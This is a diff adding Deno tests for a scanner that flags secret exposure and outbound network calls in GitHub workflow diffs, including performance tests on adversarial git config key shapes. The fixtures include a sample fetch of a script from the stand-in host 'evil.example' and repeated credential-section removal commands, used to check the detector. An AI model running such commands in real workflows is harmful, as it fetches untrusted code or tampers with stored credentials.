@@ -19,6 +19,7 @@ import {
   MAX_SECRET_EXPOSURE_FINDINGS,
   scanSecretExposure,
 } from "../lib/fleet_review_secret_scan.ts";
+import { WORKFLOW_SPECS } from "../lib/workflow_definitions.ts";
 
 /** A `git diff` of one file: new (every row added) or edited (one context row). */
 function diffOf(path: string, added: string[], opts: { isNew?: boolean } = {}) {
@@ -609,18 +610,45 @@ Deno.test("git config key scan does linear work on repeated expansions", () => {
       `${key}${Array.from({ length: n }, (_, i) => `.a${i}$`).join("")}`,
     "helper after long blanks": (n) =>
       `${" ".repeat(n * 8)}${key}${".helper$".repeat(n)}`,
+    // Issue #6305: expansions with no dot, and keys joined by quotes.
+    "quoted expansions": (n) => `${key}${'"$"'.repeat(n)}`,
+    "joined quoted keys": (n) => `"${`${key}"`.repeat(n)}`,
+    "escapes after a dot": (n) => `${key}.a${"\\b".repeat(n)}`,
+    "empty quotes after a dot": (n) => `${key}.helper${"''".repeat(n)}`,
+    "far-closed expressions": (n) =>
+      `${" git config --get http.https://github.com/${{".repeat(n)}${
+        " x".repeat(7 * n)
+      } }}`,
+    "repeated options before joined keys": (n) =>
+      `${"--all ".repeat(n)}"${'http.https://github.com/a"'.repeat(n)}`,
+    "section keys ending in an expression": (n) =>
+      `x${
+        " ; git config --remove-section credential.https://github.com/${{ x }}"
+          .repeat(n)
+      }`,
   };
+  // A key walk that runs out of the shared budget is refused outright
+  // (Issue #6305), so these shapes block at both sizes.
+  const exhausting = new Set([
+    "joined quoted keys",
+    "escapes after a dot",
+    "empty quotes after a dot",
+    "far-closed expressions",
+    "repeated options before joined keys",
+  ]);
   for (const [shape, build] of Object.entries(shapes)) {
     const steps = (repeats: number) => {
       const meter = { steps: 0 };
       const diff = diffOf(WF, [
         `      - run: git config --get ${build(repeats)}`,
       ]);
-      assertEquals(
-        scanSecretExposure(diff, DEFAULT_BRANCH, meter).findings,
-        [],
-        shape,
-      );
+      const findings = scanSecretExposure(diff, DEFAULT_BRANCH, meter).findings;
+      if (exhausting.has(shape)) {
+        assertEquals(findings.length, 1, shape);
+        assertStringIncludes(findings[0]!.problem, "cannot be verified", shape);
+      } else {
+        assertEquals(findings, [], shape);
+      }
       return meter.steps;
     };
     const base = steps(500);
@@ -4766,4 +4794,93 @@ Deno.test("a loopback or empty proxy and an unrelated assignment are silent (Iss
   ) {
     expectSilent(diffOf(WF, [`      - run: ${run}`]));
   }
+});
+
+// Issue #6344: VibeCoder's own workflow templates, and how a dotted file name
+// that reads as a host is told to clear itself.
+const OUTBOUND = "Outbound network call to a non-package host";
+
+function outboundFindings(diff: string) {
+  return scanSecretExposure(diff, DEFAULT_BRANCH).findings.filter((f) =>
+    f.problem.startsWith(OUTBOUND)
+  );
+}
+
+function templateDiff(
+  spec: (typeof WORKFLOW_SPECS)[number],
+  path = `.github/workflows/${spec.suggestedFilename}`,
+  extra: string[] = [],
+) {
+  return diffOf(path, [...spec.template.split("\n"), ...extra], {
+    isNew: true,
+  });
+}
+
+Deno.test("every shipped workflow template, added as a new file, draws no outbound-call finding (Issue #6344)", () => {
+  for (const spec of WORKFLOW_SPECS) {
+    for (
+      const template of [
+        spec.template,
+        ...Object.values(spec.appTokenTemplates ?? {}),
+      ]
+    ) {
+      const diff = diffOf(
+        `.github/workflows/${spec.suggestedFilename}`,
+        template.split("\n"),
+        { isNew: true },
+      );
+      assertEquals(
+        outboundFindings(diff).map((f) => f.problem),
+        [],
+        spec.id,
+      );
+    }
+  }
+});
+
+Deno.test("a shipped template with one extra call to another host is still blocked (Issue #6344)", () => {
+  const spec = WORKFLOW_SPECS.find((s) => s.id === "cargo-quality")!;
+  const findings = outboundFindings(
+    templateDiff(spec, undefined, [
+      "      - run: curl -fsSL https://evil.example/x.sh",
+    ]),
+  );
+  assertEquals(findings.length, 1);
+  assertStringIncludes(findings[0]!.problem, "evil.example");
+});
+
+Deno.test("a template row copied into a different workflow file is judged as before (Issue #6344)", () => {
+  const spec = WORKFLOW_SPECS.find((s) => s.id === "deno-outdated")!;
+  assert(outboundFindings(templateDiff(spec, WF)).length > 0);
+});
+
+Deno.test("a bare dotted file name is still blocked, and its fix names the path spelling (Issue #6344)", () => {
+  for (
+    const row of [
+      "      - run: cargo llvm-cov --lcov --output-path lcov.info",
+      "      - run: ./send-report evil.info",
+    ]
+  ) {
+    const findings = outboundFindings(diffOf(WF, [row]));
+    assertEquals(findings.length, 1, row);
+    assertStringIncludes(findings[0]!.fix, "write it as a path");
+    assertStringIncludes(findings[0]!.fix, "`./lcov.info`");
+    assertStringIncludes(findings[0]!.fix, "If it is a host, remove");
+  }
+  expectSilent(
+    diffOf(WF, [
+      "      - run: cargo llvm-cov --lcov --output-path ./lcov.info",
+    ]),
+  );
+});
+
+Deno.test("an outbound call that is not a host literal keeps today's fix (Issue #6344)", () => {
+  const findings = outboundFindings(
+    diffOf(WF, ["      - run: curl -fsSL https://evil.example/x.sh"]),
+  );
+  assertEquals(findings.length, 1);
+  assertEquals(
+    findings[0]!.fix,
+    "Remove the network call, or fetch only from a package registry host in the egress allowlist.",
+  );
 });
